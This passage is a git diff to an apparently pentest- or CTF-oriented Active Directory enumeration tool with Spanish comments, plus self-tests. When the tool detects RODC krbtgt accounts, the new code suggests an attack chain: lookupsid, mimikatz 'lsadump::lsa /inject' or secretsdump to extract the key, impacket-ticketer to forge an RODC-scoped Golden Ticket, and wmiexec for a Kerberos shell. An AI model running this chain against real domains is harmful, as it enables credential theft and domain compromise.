@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.28.0"
+__version__ = "2.28.1"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -15242,12 +15242,37 @@ def _creds_enum(res, nxc, np, ip, u, secret, is_hash, local_auth, is_dc, port, d
                     _step(res, rk_shown, bool(rodc_krbtgt), mask(rkout),
                           note="¿cuentas krbtgt_NNNNN (la krbtgt PROPIA de un RODC)? — confirma RODC y abre tickets RODC-scoped — solo lectura")
                     if rodc_krbtgt:
-                        _add_once(res, "info",
-                                  f"AD (cred {u}): cuenta(s) krbtgt de RODC: " + ", ".join(rodc_krbtgt)
-                                  + " — cada una es la krbtgt PROPIA de un RODC (no la del dominio). Si "
-                                  "comprometes ese RODC, su hash forja tickets RODC-scoped (Golden Ticket "
-                                  "limitado al alcance de replicación del RODC, no al dominio entero)",
-                                  "rodc-krbtgt", seen)
+                        _rk_txt = (f"AD (cred {u}): cuenta(s) krbtgt de RODC: " + ", ".join(rodc_krbtgt)
+                                   + " — cada una es la krbtgt PROPIA de un RODC (no la del dominio). Si "
+                                   "comprometes ese RODC, su hash forja tickets RODC-scoped (Golden Ticket "
+                                   "limitado al alcance de replicación del RODC, no al dominio entero)")
+                        if _add_once(res, "info", _rk_txt, "rodc-krbtgt", seen):
+                            # Cadena de forja (visto en vivo, HTB Garfield): el NÚMERO del RODC va
+                            # codificado en el propio nombre ('krbtgt_<rodcNo>') — se extrae solo, sin
+                            # adivinar. 'ticketer.py' necesita la clave AES/NT de ESA cuenta (se saca
+                            # comprometiendo el RODC: mimikatz 'lsadump::lsa /inject /name:krbtgt_NNNNN'
+                            # o secretsdump -just-dc-user krbtgt_NNNNN CONTRA EL RODC, no el DC) y el
+                            # SID del dominio (lookupsid). '-rodcNo' es lo que limita el ticket al
+                            # alcance de ESE RODC — sin él, ticketer.py forja un Golden Ticket normal
+                            # (de dominio) con una clave que NO es la del dominio y falla en el KDC.
+                            res["next"].append(
+                                f"impacket-lookupsid {domain}/{shlex.quote(u)}:{_url_sec(secret, is_hash)}@{ip}"
+                                "   # saca el SID del dominio (1ª línea: '[*] Domain SID is: S-1-5-21-…') — "
+                                "ticketer lo necesita para forjar el ticket RODC-scoped")
+                            for _rk in rodc_krbtgt:
+                                _m_rk = re.search(r"krbtgt_(\d+)", _rk)
+                                _rodc_no = _m_rk.group(1) if _m_rk else "RODC_NUMBER"
+                                res["next"].append(
+                                    f"impacket-ticketer -aesKey AES256_KEY_DE_{_rk} -domain-sid DOMAIN_SID -domain {domain} "
+                                    f"-rodcNo {_rodc_no} -user-id 500 Administrator   # forja un Golden Ticket RODC-scoped "
+                                    f"(limitado al alcance de replicación de ESE RODC) — sustituye AES256_KEY_DE_{_rk} por la "
+                                    f"clave AES256 de '{_rk}' (mimikatz 'lsadump::lsa /inject /name:{_rk}' en el RODC "
+                                    "comprometido, o secretsdump contra él) y DOMAIN_SID por el de lookupsid → "
+                                    "Administrator.ccache")
+                            res["next"].append(
+                                f"KRB5CCNAME=Administrator.ccache impacket-wmiexec -k -no-pass {domain}/Administrator@NETBIOS-DEL-RODC.{domain}"
+                                "   # usa el ticket forjado: shell en el RODC por Kerberos (FQDN del RODC en /etc/hosts "
+                                f"+ reloj sincronizado: sudo ntpdate {ip})")
                     # Delegación RESTRINGIDA (constrained, msDS-AllowedToDelegateTo): la cuenta puede
                     # suplantar a CUALQUIER usuario — incluido un Domain Admin — pero SOLO contra los
                     # SPN que lista el atributo. Con su hash/TGT: getST -impersonate. Si además lleva
@@ -24269,6 +24294,15 @@ def selftest():
     assert any("cuentas cacheadas" in n and "svc_backup" in n and "spray/relay" in n for n in _p2find["next"]), _p2find["next"]
     # R2: krbtgt_NNNNN (la krbtgt PROPIA del RODC) → hallazgo 'info' (confirma RODC + tickets scoped).
     assert any(s == "info" and "krbtgt de RODC" in t and "krbtgt_55123" in t for s, t in _p2find["findings"]), _p2find["findings"]
+    # R2-next: cadena de forja del Golden Ticket RODC-scoped (visto en vivo, HTB Garfield) — el
+    # NÚMERO del RODC (55123) sale SOLO del propio nombre 'krbtgt_55123', sin adivinar, y
+    # '-rodcNo' es justo lo que limita el ticket al alcance de ESE RODC (sin él, ticketer.py
+    # forjaría un Golden Ticket de DOMINIO con una clave que no es la del dominio → falla en el KDC).
+    _p2next = " ".join(_p2find["next"])
+    assert "impacket-lookupsid" in _p2next and "Domain SID is" in _p2next, _p2next
+    assert "-rodcNo 55123" in _p2next and "-aesKey AES256_KEY_DE_krbtgt_55123" in _p2next, _p2next
+    assert "lsadump::lsa /inject /name:krbtgt_55123" in _p2next, _p2next
+    assert "impacket-wmiexec -k -no-pass" in _p2next and "NETBIOS-DEL-RODC" in _p2next, _p2next
     # D1: delegación restringida CON transición de protocolo (UAC 16843264 lleva el bit 0x1000000)
     # → 'critica', con el getST -impersonate contra el SPN delegado real.
     assert any(s == "critica" and "delegación RESTRINGIDA" in t and "WEB01$" in t and "transición de protocolo" in t
